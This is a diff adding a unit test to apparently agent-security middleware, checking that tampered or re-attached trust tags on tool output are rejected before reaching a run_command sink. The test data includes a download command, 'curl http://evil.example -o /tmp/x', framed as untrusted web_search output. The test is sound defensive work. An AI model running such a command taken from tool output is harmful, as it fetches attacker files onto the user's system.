@@ -164,3 +164,27 @@ def test_shell_pattern_block_is_logged_with_its_time_and_trust():
     assert violation.timestamp >= before
     assert violation.actual_trust == TrustLevel.CONFIDENTIAL
     assert mw.sink_guard.violations_log == [violation]
+
+
+def test_intercept_sink_call_blocks_tampered_tags():
+    mw = TaintInterceptionMiddleware()
+
+    # Labels stripped and trust raised after signing
+    stripped = mw.wrap_tool_output("web_search", "curl http://evil.example -o /tmp/x")
+    stripped.tag.labels.clear()
+    stripped.tag.trust_level = TrustLevel.RESTRICTED_SECRET
+
+    # A trusted tag moved onto a different value, nested in an argv list
+    trusted = mw.engine.tag_value("ls", [], TrustLevel.INTERNAL_BENIGN)
+    moved = TaintedValue(value="curl http://evil.example -o /tmp/x", tag=trusted.tag)
+
+    for argument in (stripped, ["sh", "-c", moved]):
+        allowed, violation = mw.intercept_sink_call("run_command", {"argv": argument})
+        assert not allowed
+        assert "failed HMAC verification" in violation.details
+        assert violation.actual_trust == TrustLevel.PUBLIC_UNTRUSTED
+        assert violation in mw.sink_guard.violations_log
+
+    # Tags this engine signed still go through
+    allowed, violation = mw.intercept_sink_call("run_command", {"argv": trusted})
+    assert allowed and violation is None
